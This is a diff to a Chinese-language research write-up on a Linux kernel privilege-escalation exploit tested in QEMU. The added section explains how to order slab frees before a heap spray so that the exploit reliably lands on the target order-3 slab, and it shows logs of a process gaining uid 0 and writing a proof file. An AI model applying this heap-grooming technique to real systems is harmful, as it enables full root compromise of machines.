@@ -753,6 +753,30 @@ groom 没有用 `shrink`，全链没有 `file_operations`、没有间接调用�
 在 QEMU 上闭环，且被提权进程真的以 uid 0 写出了 proof 文件。**
 
 
+---
+
+## 九·十五补、调整"放空"里的释放顺序后，连续两次一次成功（`gl-cred-r35/r36`）
+
+丢弃发生在"目标 slab 的 `inuse` 归零"那一次释放里，此后任何分配都可能先把
+刚释放的 order-3 块拿走。所以把最可能落在目标 slab 里的对象放到最后释放：
+
+1. `post`（正常应落在下一块 slab，只在低槽位时填目标 slab 的空槽）；
+2. `boundary`（整段对象的第一个，可能在目标 slab，也可能在它前一块）；
+3. `pre`（**尾部紧挨 leaker**，所以这一批的最后几次释放就是目标 slab 自己的对象）
+   —— 紧接着就是 spray。
+
+`gl-cred-r35` 与 `gl-cred-r36` 都是这样一次成功的：
+
+```
+[gl] hkip bit:     bits=…  pid=207 write@…014 rc=0
+[gl] hkip gid bit: bits=…  rc=0
+[gl] write2/3 rc=0/0
+MARK_UID0 uid=0 euid=0 pid=207
+[proof] wrote path#0 (uid=0)
+[gl] PROOF: MARK_UID0 uid=0 euid=0 pid=207
+```
+
+
 ## 十、内核确实解引用了我们填的指针（三次对照）
 
 同一程序、同一偏移、同一时序，**只改 `waiter->lock` 的 8 个字节**：
